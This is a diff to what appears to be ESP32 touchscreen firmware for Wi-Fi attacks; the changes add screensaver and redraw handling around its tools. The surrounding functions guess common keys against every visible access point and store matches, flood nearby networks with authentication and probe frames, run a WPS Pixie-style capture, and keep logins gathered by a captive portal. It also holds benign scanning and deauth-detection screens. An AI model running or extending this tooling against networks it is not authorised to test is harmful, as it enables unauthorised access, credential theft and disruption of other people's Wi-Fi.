+    auto drawCleared = [&]() {
+      ft.fillScreen(C_BG);
+      ui.header("PASS TEST", true);
+      ft.setTextDatum(TL_DATUM);
+      ft.setTextColor(C_GOOD, C_BG);
+      ft.drawString("failed list cleared", 12, 60, 2);
+      ft.setTextColor(C_MUTED, C_BG);
+      ft.drawString("every network is tested again", 12, 86, 1);
+      ui.footer("TAP = BACK");
+    };
+    drawCleared();
     int fx, fy;
-    ui.waitTap(fx, fy, true);
+    ssWaitTapDraw(ui, fx, fy, true, drawCleared);
     ui.waitRelease(400);
     return;
   }
@@ -3055,13 +3898,17 @@ void credTest(UI &ui) {
   int n = scanNets(nets, 24, &ui);
   if (n < 0) return;
   if (n == 0) {
-    t.fillScreen(C_BG);
-    ui.header("PASS SWEEP", true);
-    t.setTextColor(C_BAD, C_BG);
-    t.drawString("No networks found.", 12, 60, 2);
-    ui.footer("BOOT = BACK");
+    auto drawNoNets = [&]() {
+      t.fillScreen(C_BG);
+      ui.header("PASS SWEEP", true);
+      t.setTextDatum(TL_DATUM);
+      t.setTextColor(C_BAD, C_BG);
+      t.drawString("No networks found.", 12, 60, 2);
+      ui.footer("BOOT = BACK");
+    };
+    drawNoNets();
     int x, y;
-    ui.waitTap(x, y, true);
+    ssWaitTapDraw(ui, x, y, true, drawNoNets);
     ui.waitRelease(400);
     restoreWifiDefaults();
     WiFi.mode(WIFI_OFF);
@@ -3085,10 +3932,53 @@ void credTest(UI &ui) {
   int checked = 0;
   int skipped = 0;
 
-  auto waitConnect = [&](uint32_t ms) {
+  auto drawSweepBase = [&]() {
+    t.fillScreen(C_BG);
+    ui.header("PASS SWEEP", true);
+    t.setTextDatum(TL_DATUM);
+    t.setTextColor(C_MUTED, C_BG);
+    t.drawString("5 common keys x visible APs", 12, 40, 1);
+    ui.footer("BOOT / TAP = STOP");
+  };
+  auto drawApProgress = [&](const Net &net, int ni, int pi) {
+    drawSweepBase();
+    t.setTextDatum(TL_DATUM);
+    t.setTextColor(C_MUTED, C_BG);
+    char line[40];
+    snprintf(line, sizeof(line), "AP %d / %d", ni + 1, n);
+    t.drawString(line, 12, 60, 1);
+    char sbuf[40];
+    ui.textFit(net.ssid.c_str(), sbuf, sizeof(sbuf), W - 24, 2);
+    t.setTextColor(C_TEXT, C_BG);
+    t.drawString(sbuf, 12, 74, 2);
+    if (pi < 0) {
+      t.setTextColor(C_AMBER, C_BG);
+      t.drawString("open ap - trying", 12, 108, 1);
+    } else {
+      t.setTextColor(C_MUTED, C_BG);
+      char kline[28];
+      snprintf(kline, sizeof(kline), "key %d / %d", pi + 1, keyCount);
+      t.drawString(kline, 12, 102, 1);
+      t.setTextColor(C_AMBER, C_BG);
+      t.drawString(quickKeys[pi], 12, 114, 4);
+    }
+  };
+
+  auto waitConnect = [&](uint32_t ms, const std::function<void()> &redraw) {
     uint32_t start = millis();
-    while (millis() - start < ms) {
-      uint32_t elapsed = millis() - start;
+    uint32_t slept = 0;
+    for (;;) {
+      uint32_t t0 = millis();
+      if (ssActive(ui, 25)) {
+        slept += millis() - t0;
+        continue;
+      }
+      if (ssJustWoke(ui)) {
+        redraw();
+        continue;
+      }
+      uint32_t elapsed = millis() - start - slept;
+      if (elapsed >= ms) return false;
       wl_status_t st = WiFi.status();
       if (st == WL_CONNECTED) return true;
       if (elapsed > 1200 && (st == WL_CONNECT_FAILED || st == WL_NO_SSID_AVAIL))
@@ -3107,10 +3997,15 @@ void credTest(UI &ui) {
       }
       delay(25);
     }
-    return false;
+  };
+
+  auto waitAwake = [&]() {
+    while (ssActive(ui)) {}
+    (void)ssJustWoke(ui);
   };
 
   for (int ni = 0; ni < n && !stop; ni++) {
+    waitAwake();
     if (ui.exitRequested(true)) { stop = true; break; }
     Net &net = nets[ni];
     if (net.hidden) continue;
@@ -3120,7 +4015,8 @@ void credTest(UI &ui) {
              net.bssid[5]);
     if (failHas(bkey)) {
       skipped++;
-      t.fillRect(0, 56, W, H - 56 - FOOTER_H, C_BG);
+      waitAwake();
+      drawSweepBase();
       t.setTextDatum(TL_DATUM);
       t.setTextColor(C_MUTED, C_BG);
       char line[40];
@@ -3136,9 +4032,14 @@ void credTest(UI &ui) {
       char fbuf[24];
       snprintf(fbuf, sizeof(fbuf), "skipped %d", skipped);
       t.drawString(fbuf, 12, 130, 1);
-      delay(250);
-      if (digitalRead(0) == LOW || ui.exitRequested(true) ||
-          ui.touch().pressed()) {
+      uint32_t skipUntil = millis() + 250;
+      while (millis() < skipUntil) {
+        if (ssActive(ui)) continue;
+        if (ssJustWoke(ui)) continue;
+        if (digitalRead(0) == LOW || ui.touch().pressed()) break;
+        delay(10);
+      }
+      if (!ssActive(ui) && (digitalRead(0) == LOW || ui.touch().pressed())) {
         ui.waitRelease(400);
         stop = true;
       }
@@ -3146,28 +4047,17 @@ void credTest(UI &ui) {
     }
     checked++;
 
-    t.fillRect(0, 56, W, H - 56 - FOOTER_H, C_BG);
-    t.setTextDatum(TL_DATUM);
-    t.setTextColor(C_MUTED, C_BG);
-    char line[40];
-    snprintf(line, sizeof(line), "AP %d / %d", ni + 1, n);
-    t.drawString(line, 12, 60, 1);
-
-    char sbuf[40];
-    ui.textFit(net.ssid.c_str(), sbuf, sizeof(sbuf), W - 24, 2);
-    t.setTextColor(C_TEXT, C_BG);
-    t.drawString(sbuf, 12, 74, 2);
-
     bool got = false;
     const char *gotPass = nullptr;
 
     if (net.open) {
-      t.setTextColor(C_AMBER, C_BG);
-      t.drawString("open ap - trying", 12, 108, 1);
+      auto redraw = [&]() { drawApProgress(net, ni, -1); };
+      waitAwake();
+      redraw();
       WiFi.disconnect(false, true);
       delay(30);
       WiFi.begin(net.ssid.c_str(), nullptr, net.ch, net.bssid);
-      if (waitConnect(3000)) {
+      if (waitConnect(3000, redraw)) {
         got = true;
         gotPass = "(open)";
       }
@@ -3175,25 +4065,21 @@ void credTest(UI &ui) {
       delay(30);
     } else {
       for (int pi = 0; pi < keyCount && !stop && !got; pi++) {
-        t.fillRect(0, 100, W, 54, C_BG);
-        t.setTextColor(C_MUTED, C_BG);
-        char kline[28];
-        snprintf(kline, sizeof(kline), "key %d / %d", pi + 1, keyCount);
-        t.drawString(kline, 12, 102, 1);
-        t.setTextColor(C_AMBER, C_BG);
-        t.drawString(quickKeys[pi], 12, 114, 4);
+        auto redraw = [&]() { drawApProgress(net, ni, pi); };
+        waitAwake();
+        redraw();
 
         WiFi.disconnect(false, true);
         delay(30);
         WiFi.begin(net.ssid.c_str(), quickKeys[pi], net.ch, net.bssid);
-        if (waitConnect(3800)) {
+        if (waitConnect(3800, redraw)) {
           got = true;
           gotPass = quickKeys[pi];
         }
         WiFi.disconnect(false, true);
         delay(30);
 
-        if (ui.touch().pressed()) {
+        if (!ssActive(ui) && ui.touch().pressed()) {
           ui.waitRelease(400);
           stop = true;
         }
@@ -3244,35 +4130,40 @@ void credTest(UI &ui) {
   ui.waitRelease(400);
   restoreWifiDefaults();
   WiFi.mode(WIFI_OFF);
+  while (ssActive(ui)) {}
+  (void)ssJustWoke(ui);
 
-  t.fillScreen(C_BG);
-  ui.header("PASS SWEEP", true);
-  t.setTextDatum(TL_DATUM);
-  t.setTextColor(stop ? C_AMBER : C_GOOD, C_BG);
-  t.drawString(stop ? "STOPPED" : "SWEEP DONE", 12, 52, 4);
+  auto drawDone = [&]() {
+    t.fillScreen(C_BG);
+    ui.header("PASS SWEEP", true);
+    t.setTextDatum(TL_DATUM);
+    t.setTextColor(stop ? C_AMBER : C_GOOD, C_BG);
+    t.drawString(stop ? "STOPPED" : "SWEEP DONE", 12, 52, 4);
 
-  t.setTextColor(C_MUTED, C_BG);
-  t.drawString("checked", 12, 96, 1);
-  t.setTextColor(C_TEXT, C_BG);
-  char nbuf[20];
-  snprintf(nbuf, sizeof(nbuf), "%d", checked);
-  t.drawString(nbuf, 12, 108, 2);
+    t.setTextColor(C_MUTED, C_BG);
+    t.drawString("checked", 12, 96, 1);
+    t.setTextColor(C_TEXT, C_BG);
+    char nbuf[20];
+    snprintf(nbuf, sizeof(nbuf), "%d", checked);
+    t.drawString(nbuf, 12, 108, 2);
 
-  t.setTextColor(C_MUTED, C_BG);
-  t.drawString("found", 120, 96, 1);
-  t.setTextColor(C_AMBER, C_BG);
-  char fbuf[20];
-  snprintf(fbuf, sizeof(fbuf), "%d", foundCount);
-  t.drawString(fbuf, 120, 108, 2);
+    t.setTextColor(C_MUTED, C_BG);
+    t.drawString("found", 120, 96, 1);
+    t.setTextColor(C_AMBER, C_BG);
+    char fbuf[20];
+    snprintf(fbuf, sizeof(fbuf), "%d", foundCount);
+    t.drawString(fbuf, 120, 108, 2);
 
-  t.setTextColor(C_MUTED, C_BG);
-  char kbuf[28];
-  snprintf(kbuf, sizeof(kbuf), "tested %d  skipped %d", checked, skipped);
-  t.drawString(kbuf, 12, 138, 1);
-  t.drawString("matches are in SAVED CREDS", 12, 152, 1);
-  ui.footer("TAP = BACK");
+    t.setTextColor(C_MUTED, C_BG);
+    char kbuf[28];
+    snprintf(kbuf, sizeof(kbuf), "tested %d  skipped %d", checked, skipped);
+    t.drawString(kbuf, 12, 138, 1);
+    t.drawString("matches are in SAVED CREDS", 12, 152, 1);
+    ui.footer("TAP = BACK");
+  };
+  drawDone();
   int x, y;
-  ui.waitTap(x, y, true);
+  ssWaitTapDraw(ui, x, y, true, drawDone);
   ui.waitRelease(400);
 }
 
@@ -3350,6 +4241,7 @@ void IRAM_ATTR wpsSniffer(void *buf, wifi_promiscuous_pkt_type_t type) {
 }  // namespace
 
 void wpsScan(UI &ui) {
+  ui.screensaverReset();
   TFT_eSPI &t = ui.tft();
   int W = t.width();
   int H = t.height();
@@ -3360,12 +4252,15 @@ void wpsScan(UI &ui) {
     memset(gWps, 0, sizeof(gWps));
     portEXIT_CRITICAL(&gWpsMux);
 
-    t.fillScreen(C_BG);
-    ui.header("WPS SCAN", true);
-    t.setTextDatum(TL_DATUM);
-    t.setTextColor(C_MUTED, C_BG);
-    t.drawString("Sniffing beacons for WPS IE...", 12, 44, 1);
-    t.drawString("BOOT = STOP", 12, 58, 1);
+    auto drawScanBase = [&]() {
+      t.fillScreen(C_BG);
+      ui.header("WPS SCAN", true);
+      t.setTextDatum(TL_DATUM);
+      t.setTextColor(C_MUTED, C_BG);
+      t.drawString("Sniffing beacons for WPS IE...", 12, 44, 1);
+      t.drawString("BOOT = STOP", 12, 58, 1);
+    };
+    drawScanBase();
 
     WiFi.mode(WIFI_STA);
     WiFi.disconnect();
@@ -3381,24 +4276,31 @@ void wpsScan(UI &ui) {
     uint32_t lastDraw = 0;
     bool cancelled = false;
     while (millis() - start < 15000) {
-      if (digitalRead(0) == LOW) {
-        cancelled = true;
-        break;
+      bool asleep = ssActive(ui);
+      if (!asleep && ssJustWoke(ui)) {
+        drawScanBase();
+        lastDraw = 0;
       }
-      if (ui.exitRequested(true)) {
-        cancelled = true;
-        break;
-      }
-      if (ui.touch().pressed()) {
-        ui.waitRelease(400);
-        cancelled = true;
-        break;
+      if (!asleep) {
+        if (digitalRead(0) == LOW) {
+          cancelled = true;
+          break;
+        }
+        if (ui.exitRequested(true)) {
+          cancelled = true;
+          break;
+        }
+        if (ui.touch().pressed()) {
+          ui.waitRelease(400);
+          cancelled = true;
+          break;
+        }
       }
 
       int ch = 1 + ((millis() - start) / 600) % 13;
       esp_wifi_set_channel(ch, WIFI_SECOND_CHAN_NONE);
 
-      if (millis() - lastDraw > 250) {
+      if (!asleep && millis() - lastDraw > 250) {
         lastDraw = millis();
         portENTER_CRITICAL(&gWpsMux);
         int found = gWpsFound;
@@ -3427,6 +4329,9 @@ void wpsScan(UI &ui) {
       return;
     }
 
+    while (ssActive(ui)) delay(10);
+    ssJustWoke(ui);
+
     WpsAp results[24];
     int count;
     portENTER_CRITICAL(&gWpsMux);
@@ -3434,41 +4339,25 @@ void wpsScan(UI &ui) {
     memcpy(results, gWps, sizeof(WpsAp) * count);
     portEXIT_CRITICAL(&gWpsMux);
 
-    t.fillScreen(C_BG);
-    ui.header("WPS SCAN", true);
-    t.setTextDatum(TL_DATUM);
-    t.setTextColor(C_MUTED, C_BG);
-    char head[40];
-    snprintf(head, sizeof(head), "%d WPS-enabled APs", count);
-    t.drawString(head, 12, 40, 1);
-
-    if (count == 0) {
-      t.setTextColor(C_BAD, C_BG);
-      t.drawString("No WPS APs found.", 12, 68, 2);
-    }
-
     int top = 58;
     int rowH = 30;
     int visible = (H - top - FOOTER_H) / rowH;
     if (visible < 1) visible = 1;
     int first = 0;
-    if (count == 0) {
-      ui.footer("TAP = RESCAN      BOOT = BACK");
-      int x, y;
-      bool got = ui.waitTap(x, y, true);
-      if (!got || (x < 48 && y < HEADER_H)) {
-        ui.waitRelease(400);
-        WiFi.mode(WIFI_OFF);
-        return;
-      }
-      continue;
-    }
-    for (;;) {
+    auto drawResults = [&]() {
       t.fillScreen(C_BG);
       ui.header("WPS SCAN", true);
       t.setTextDatum(TL_DATUM);
       t.setTextColor(C_MUTED, C_BG);
+      char head[40];
+      snprintf(head, sizeof(head), "%d WPS-enabled APs", count);
       t.drawString(head, 12, 40, 1);
+      if (count == 0) {
+        t.setTextColor(C_BAD, C_BG);
+        t.drawString("No WPS APs found.", 12, 68, 2);
+        ui.footer("TAP = RESCAN      BOOT = BACK");
+        return;
+      }
       if (first > count - visible) first = count - visible;
       if (first < 0) first = 0;
       for (int i = 0; i < visible && first + i < count; i++) {
@@ -3477,9 +4366,16 @@ void wpsScan(UI &ui) {
         uint16_t bg = (i & 1) ? C_PANEL : C_BG;
         t.fillRect(0, y, W, rowH - 1, bg);
 
+        char right[20];
+        snprintf(right, sizeof(right), "2.4G ch%u %d", results[idx].ch,
+                 results[idx].rssi);
+        int rightW = t.textWidth(right, 2);
+        int ssidMax = W - 34 - rightW - 10 - 8;
+        if (ssidMax < 40) ssidMax = 40;
+
         char ssid[40];
         ui.textFit(results[idx].ssid[0] ? results[idx].ssid : "(hidden)", ssid,
-                   sizeof(ssid), W - 140, 2);
+                   sizeof(ssid), ssidMax, 2);
 
         t.setTextDatum(TL_DATUM);
         t.setTextColor(C_TEXT, bg);
@@ -3487,9 +4383,6 @@ void wpsScan(UI &ui) {
 
         t.setTextDatum(TR_DATUM);
         t.setTextColor(C_AMBER, bg);
-        char right[20];
-        snprintf(right, sizeof(right), "2.4G ch%u %d", results[idx].ch,
-                 results[idx].rssi);
         t.drawString(right, W - 34, y + 2, 2);
       }
       if (count > visible) {
@@ -3499,14 +4392,20 @@ void wpsScan(UI &ui) {
       }
       ui.footer(count > visible ? "2.4G  EDGE=SCROLL TAP=RESCAN X=BACK"
                                 : "2.4G ONLY  TAP=RESCAN  BOOT=BACK");
-
+    };
+    for (;;) {
+      if (ssActive(ui)) continue;
+      ssJustWoke(ui);
+      drawResults();
       int x, y;
-      bool got = ui.waitTap(x, y, true);
-      if (!got || (x < 48 && y < HEADER_H)) {
+      int wr = ssWaitTap(ui, x, y, true);
+      if (wr == SS_WAIT_WOKE) continue;
+      if (wr == SS_WAIT_BACK || (x < 48 && y < HEADER_H)) {
         ui.waitRelease(400);
         WiFi.mode(WIFI_OFF);
         return;
       }
+      if (count == 0) break;
       if (count > visible && x > W - 30) {
         if (y < H / 2) {
           if (first > 0) first--;
@@ -3649,6 +4548,7 @@ void reconStop() {
 }  // namespace
 
 void probeSniff(UI &ui) {
+  ui.screensaverReset();
   TFT_eSPI &t = ui.tft();
   int W = t.width();
   int H = t.height();
@@ -3675,25 +4575,31 @@ void probeSniff(UI &ui) {
   int first = 0;
 
   while (digitalRead(0) == HIGH) {
-    if (ui.exitRequested(false)) break;
-    if (ui.touch().pressed()) {
-      int tx = 0, ty = 0;
-      bool hit = ui.touch().read(tx, ty);
-      ui.waitRelease(400);
-      int liveN;
-      portENTER_CRITICAL(&gReconMux);
-      liveN = gProbeCount;
-      portEXIT_CRITICAL(&gReconMux);
-      if (hit && rows > 0 && liveN > rows && tx > W - 30) {
-        if (ty < H / 2) {
-          if (first > 0) first--;
-        } else if (first + rows < liveN) {
-          first++;
+    bool asleep = ssActive(ui);
+    if (!asleep && ssJustWoke(ui)) {
+      lastDraw = 0;
+    }
+    if (!asleep) {
+      if (ui.exitRequested(false)) break;
+      if (ui.touch().pressed()) {
+        int tx = 0, ty = 0;
+        bool hit = ui.touch().read(tx, ty);
+        ui.waitRelease(400);
+        int liveN;
+        portENTER_CRITICAL(&gReconMux);
+        liveN = gProbeCount;
+        portEXIT_CRITICAL(&gReconMux);
+        if (hit && rows > 0 && liveN > rows && tx > W - 30) {
+          if (ty < H / 2) {
+            if (first > 0) first--;
+          } else if (first + rows < liveN) {
+            first++;
+          }
+          lastDraw = 0;
+          continue;
         }
-        lastDraw = 0;
-        continue;
+        break;
       }
-      break;
     }
     if (millis() - start > 150) {
       start = millis();
@@ -3701,7 +4607,7 @@ void probeSniff(UI &ui) {
       esp_wifi_set_channel(hop, WIFI_SECOND_CHAN_NONE);
     }
 
-    if (millis() - lastDraw > 400) {
+    if (!asleep && millis() - lastDraw > 400) {
       lastDraw = millis();
       ProbeDev snap[40];
       int n;
@@ -3783,6 +4689,7 @@ void probeSniff(UI &ui) {
 }
 
 void channelMap(UI &ui) {
+  ui.screensaverReset();
   TFT_eSPI &t = ui.tft();
   int W = t.width();
   int H = t.height();
@@ -3803,10 +4710,16 @@ void channelMap(UI &ui) {
   uint8_t hop = 1;
 
   while (digitalRead(0) == HIGH) {
-    if (ui.exitRequested(true)) break;
-    if (ui.touch().pressed()) {
-      ui.waitRelease(400);
-      break;
+    bool asleep = ssActive(ui);
+    if (!asleep && ssJustWoke(ui)) {
+      drawAt = 0;
+    }
+    if (!asleep) {
+      if (ui.exitRequested(true)) break;
+      if (ui.touch().pressed()) {
+        ui.waitRelease(400);
+        break;
+      }
     }
     if (millis() - hopAt > 130) {
       hopAt = millis();
@@ -3814,7 +4727,7 @@ void channelMap(UI &ui) {
       esp_wifi_set_channel(hop, WIFI_SECOND_CHAN_NONE);
     }
 
-    if (millis() - drawAt > 350) {
+    if (!asleep && millis() - drawAt > 350) {
       drawAt = millis();
       uint32_t counts[14];
       uint32_t total = 0;
@@ -3863,6 +4776,7 @@ void channelMap(UI &ui) {
 }
 
 void deauthIds(UI &ui) {
+  ui.screensaverReset();
   TFT_eSPI &t = ui.tft();
   int W = t.width();
   int H = t.height();
@@ -3888,10 +4802,16 @@ void deauthIds(UI &ui) {
   bool flash = false;
 
   while (digitalRead(0) == HIGH) {
-    if (ui.exitRequested(true)) break;
-    if (ui.touch().pressed()) {
-      ui.waitRelease(400);
-      break;
+    bool asleep = ssActive(ui);
+    if (!asleep && ssJustWoke(ui)) {
+      drawAt = 0;
+    }
+    if (!asleep) {
+      if (ui.exitRequested(true)) break;
+      if (ui.touch().pressed()) {
+        ui.waitRelease(400);
+        break;
+      }
     }
     if (millis() - hopAt > 130) {
       hopAt = millis();
@@ -3899,7 +4819,7 @@ void deauthIds(UI &ui) {
       esp_wifi_set_channel(hop, WIFI_SECOND_CHAN_NONE);
     }
 
-    if (millis() - drawAt > 300) {
+    if (!asleep && millis() - drawAt > 300) {
       drawAt = millis();
       uint32_t de, dis;
       int total;
@@ -3964,12 +4884,15 @@ void deauthIds(UI &ui) {
 }
 
 void savedLogins(UI &ui) {
+  ui.screensaverReset();
   TFT_eSPI &t = ui.tft();
   int W = t.width();
   int H = t.height();
 
   int page = 0;
   for (;;) {
+    if (ssActive(ui)) continue;
+    ssJustWoke(ui);
     Preferences p;
     p.begin("cydsavedLogins", false);
     String log = p.getString("log", "");
@@ -3986,7 +4909,7 @@ void savedLogins(UI &ui) {
       t.drawString("portal + credential test save here", 12, 96, 1);
       ui.footer("BOOT = BACK");
       int x, y;
-      ui.waitTap(x, y, true);
+      if (ssWaitTap(ui, x, y, true) == SS_WAIT_WOKE) continue;
       return;
     }
 
@@ -4042,8 +4965,9 @@ void savedLogins(UI &ui) {
 
     ui.footer("TAP = CLEAR   GUTTER = PAGE");
     int x, ytap;
-    bool got = ui.waitTap(x, ytap, true);
-    if (!got || (x < 48 && ytap < HEADER_H)) return;
+    int wr = ssWaitTap(ui, x, ytap, true);
+    if (wr == SS_WAIT_WOKE) continue;
+    if (wr == SS_WAIT_BACK || (x < 48 && ytap < HEADER_H)) return;
     if (x >= W - 28 && total > perPage) {
       if (ytap < H / 2) { if (page > 0) page--; }
       else { if (page + 1 < pages) page++; }
@@ -4062,7 +4986,10 @@ void savedLogins(UI &ui) {
       t.setTextDatum(TL_DATUM);
       t.setTextColor(C_GOOD, C_BG);
       t.drawString("cleared.", 12, 64, 2);
-      delay(700);
+      uint32_t until = millis() + 700;
+      while (millis() < until) {
+        if (!ssActive(ui)) delay(10);
+      }
     }
   }
 }
@@ -4120,6 +5047,7 @@ bool sendProbeFrame(uint8_t ch) {
 }  // namespace
 
 void authLoad(UI &ui) {
+  ui.screensaverReset();
   TFT_eSPI &t = ui.tft();
   int W = t.width();
   int H = t.height();
@@ -4133,11 +5061,17 @@ void authLoad(UI &ui) {
   int n = scanNets(nets, 24, &ui);
   if (n < 0) return;
   if (n <= 0) {
-    t.setTextColor(C_BAD, C_BG);
-    t.drawString("no networks", 12, 60, 2);
-    ui.footer("BOOT = BACK");
+    auto drawNone = [&]() {
+      t.fillScreen(C_BG);
+      ui.header("AUTH FLOOD", true);
+      t.setTextDatum(TL_DATUM);
+      t.setTextColor(C_BAD, C_BG);
+      t.drawString("no networks", 12, 60, 2);
+      ui.footer("BOOT = BACK");
+    };
+    drawNone();
     int x, y;
-    ui.waitTap(x, y, true);
+    ssWaitTapDraw(ui, x, y, true, drawNone);
     ui.waitRelease(400);
     restoreWifiDefaults();
     WiFi.mode(WIFI_OFF);
@@ -4166,20 +5100,28 @@ void authLoad(UI &ui) {
 
   bool stop = false;
   while (digitalRead(0) == HIGH && !stop) {
-    if (ui.exitRequested(true)) break;
-    if (ui.touch().pressed()) {
-      ui.waitRelease(400);
-      break;
+    bool asleep = ssActive(ui);
+    if (!asleep && ssJustWoke(ui)) {
+      t.fillScreen(C_BG);
+      ui.header("AUTH FLOOD", true);
+      lastDraw = 0;
+    }
+    if (!asleep) {
+      if (ui.exitRequested(true)) break;
+      if (ui.touch().pressed()) {
+        ui.waitRelease(400);
+        break;
+      }
     }
     for (int i = 0; i < 40; i++) {
-      if ((i & 7) == 0 && ui.exitRequested(true)) {
+      if ((i & 7) == 0 && !asleep && ui.exitRequested(true)) {
         stop = true;
         break;
       }
       if (sendAuthFrame(ap)) sent++;
       if ((i & 7) == 7) yield();
     }
-    if (millis() - lastDraw > 250) {
+    if (!asleep && millis() - lastDraw > 250) {
       lastDraw = millis();
       t.fillRect(0, HEADER_H, W, H - HEADER_H - FOOTER_H, C_BG);
       t.setTextDatum(TL_DATUM);
@@ -4218,6 +5160,7 @@ void authLoad(UI &ui) {
 }
 
 void probeLoad(UI &ui) {
+  ui.screensaverReset();
   TFT_eSPI &t = ui.tft();
   int W = t.width();
   int H = t.height();
@@ -4233,13 +5176,19 @@ void probeLoad(UI &ui) {
 
   bool stop = false;
   while (digitalRead(0) == HIGH && !stop) {
-    if (ui.exitRequested(true)) break;
-    if (ui.touch().pressed()) {
-      ui.waitRelease(400);
-      break;
+    bool asleep = ssActive(ui);
+    if (!asleep && ssJustWoke(ui)) {
+      lastDraw = 0;
+    }
+    if (!asleep) {
+      if (ui.exitRequested(true)) break;
+      if (ui.touch().pressed()) {
+        ui.waitRelease(400);
+        break;
+      }
     }
     for (int i = 0; i < 30; i++) {
-      if ((i & 7) == 0 && ui.exitRequested(true)) {
+      if ((i & 7) == 0 && !asleep && ui.exitRequested(true)) {
         stop = true;
         break;
       }
@@ -4251,7 +5200,7 @@ void probeLoad(UI &ui) {
       hop = (hop >= 13) ? 1 : hop + 1;
       esp_wifi_set_channel(hop, WIFI_SECOND_CHAN_NONE);
     }
-    if (millis() - lastDraw > 250) {
+    if (!asleep && millis() - lastDraw > 250) {
       lastDraw = millis();
       t.fillScreen(C_BG);
       ui.header("PROBE FLOOD", true);
@@ -4363,6 +5312,7 @@ void IRAM_ATTR pixieCb(void *buf, wifi_promiscuous_pkt_type_t type) {
 }  // namespace
 
 void wpsPixie(UI &ui) {
+  ui.screensaverReset();
   TFT_eSPI &t = ui.tft();
   int W = t.width();
   int H = t.height();
@@ -4377,11 +5327,14 @@ void wpsPixie(UI &ui) {
   WiFi.disconnect();
   delay(120);
 
-  t.fillScreen(C_BG);
-  ui.header("WPS CAPTURE", true);
-  t.setTextDatum(TL_DATUM);
-  t.setTextColor(C_MUTED, C_BG);
-  t.drawString("scanning for WPS...", 12, 48, 1);
+  auto drawScanBase = [&]() {
+    t.fillScreen(C_BG);
+    ui.header("WPS CAPTURE", true);
+    t.setTextDatum(TL_DATUM);
+    t.setTextColor(C_MUTED, C_BG);
+    t.drawString("scanning for WPS...", 12, 48, 1);
+  };
+  drawScanBase();
 
   wifi_promiscuous_filter_t flt;
   flt.filter_mask = WIFI_PROMIS_FILTER_MASK_MGMT;
@@ -4391,18 +5344,24 @@ void wpsPixie(UI &ui) {
   uint32_t start = millis();
   bool scanCancelled = false;
   while (millis() - start < 9000) {
-    if (digitalRead(0) == LOW) {
-      scanCancelled = true;
-      break;
+    bool asleep = ssActive(ui);
+    if (!asleep && ssJustWoke(ui)) {
+      drawScanBase();
     }
-    if (ui.exitRequested(true)) {
-      scanCancelled = true;
-      break;
-    }
-    if (ui.touch().pressed()) {
-      ui.waitRelease(400);
-      scanCancelled = true;
-      break;
+    if (!asleep) {
+      if (digitalRead(0) == LOW) {
+        scanCancelled = true;
+        break;
+      }
+      if (ui.exitRequested(true)) {
+        scanCancelled = true;
+        break;
+      }
+      if (ui.touch().pressed()) {
+        ui.waitRelease(400);
+        scanCancelled = true;
+        break;
+      }
     }
     int ch = 1 + ((millis() - start) / 500) % 13;
     esp_wifi_set_channel(ch, WIFI_SECOND_CHAN_NONE);
@@ -4418,6 +5377,9 @@ void wpsPixie(UI &ui) {
     return;
   }
 
+  while (ssActive(ui)) delay(10);
+  ssJustWoke(ui);
+
   WpsAp results[24];
   int count;
   portENTER_CRITICAL(&gWpsMux);
@@ -4426,14 +5388,17 @@ void wpsPixie(UI &ui) {
   portEXIT_CRITICAL(&gWpsMux);
 
   if (count == 0) {
-    t.fillScreen(C_BG);
-    ui.header("WPS CAPTURE", true);
-    t.setTextDatum(TL_DATUM);
-    t.setTextColor(C_BAD, C_BG);
-    t.drawString("No WPS APs found.", 12, 60, 2);
-    ui.footer("BOOT = BACK");
+    auto drawNone = [&]() {
+      t.fillScreen(C_BG);
+      ui.header("WPS CAPTURE", true);
+      t.setTextDatum(TL_DATUM);
+      t.setTextColor(C_BAD, C_BG);
+      t.drawString("No WPS APs found.", 12, 60, 2);
+      ui.footer("BOOT = BACK");
+    };
+    drawNone();
     int x, y;
-    ui.waitTap(x, y, true);
+    ssWaitTapDraw(ui, x, y, true, drawNone);
     ui.waitRelease(400);
     restoreWifiDefaults();
     WiFi.mode(WIFI_OFF);
@@ -4450,14 +5415,17 @@ void wpsPixie(UI &ui) {
     named++;
   }
   if (named == 0) {
-    t.fillScreen(C_BG);
-    ui.header("WPS CAPTURE", true);
-    t.setTextDatum(TL_DATUM);
-    t.setTextColor(C_BAD, C_BG);
-    t.drawString("No named WPS APs.", 12, 60, 2);
-    ui.footer("BOOT = BACK");
+    auto drawNoNamed = [&]() {
+      t.fillScreen(C_BG);
+      ui.header("WPS CAPTURE", true);
+      t.setTextDatum(TL_DATUM);
+      t.setTextColor(C_BAD, C_BG);
+      t.drawString("No named WPS APs.", 12, 60, 2);
+      ui.footer("BOOT = BACK");
+    };
+    drawNoNamed();
     int x, y;
-    ui.waitTap(x, y, true);
+    ssWaitTapDraw(ui, x, y, true, drawNoNamed);
     ui.waitRelease(400);
     restoreWifiDefaults();
     WiFi.mode(WIFI_OFF);
@@ -4493,16 +5461,19 @@ void wpsPixie(UI &ui) {
     if (wpsOk) esp_wifi_wps_disable();
     restoreWifiDefaults();
     WiFi.mode(WIFI_OFF);
-    t.fillScreen(C_BG);
-    ui.header("WPS CAPTURE", true);
-    t.setTextDatum(TL_DATUM);
-    t.setTextColor(C_BAD, C_BG);
-    t.drawString("WPS start failed.", 12, 60, 2);
-    t.setTextColor(C_MUTED, C_BG);
-    t.drawString("tap or BOOT to return", 12, 90, 1);
-    ui.footer("TAP / BOOT = BACK");
+    auto drawStartFail = [&]() {
+      t.fillScreen(C_BG);
+      ui.header("WPS CAPTURE", true);
+      t.setTextDatum(TL_DATUM);
+      t.setTextColor(C_BAD, C_BG);
+      t.drawString("WPS start failed.", 12, 60, 2);
+      t.setTextColor(C_MUTED, C_BG);
+      t.drawString("tap or BOOT to return", 12, 90, 1);
+      ui.footer("TAP / BOOT = BACK");
+    };
+    drawStartFail();
     int fx, fy;
-    ui.waitTap(fx, fy, true);
+    ssWaitTapDraw(ui, fx, fy, true, drawStartFail);
     ui.waitRelease(400);
     return;
   }
@@ -4517,14 +5488,20 @@ void wpsPixie(UI &ui) {
   uint32_t began = millis();
   uint32_t lastDraw = 0;
   while (digitalRead(0) == HIGH) {
-    if (ui.exitRequested(true)) break;
-    if (ui.touch().pressed()) {
-      ui.waitRelease(400);
-      break;
+    bool asleep = ssActive(ui);
+    if (!asleep && ssJustWoke(ui)) {
+      lastDraw = 0;
+    }
+    if (!asleep) {
+      if (ui.exitRequested(true)) break;
+      if (ui.touch().pressed()) {
+        ui.waitRelease(400);
+        break;
+      }
     }
     if (millis() - began > 60000) break;
 
-    if (millis() - lastDraw > 350) {
+    if (!asleep && millis() - lastDraw > 350) {
       lastDraw = millis();
       uint32_t frames;
       uint8_t seen, lastMsg;
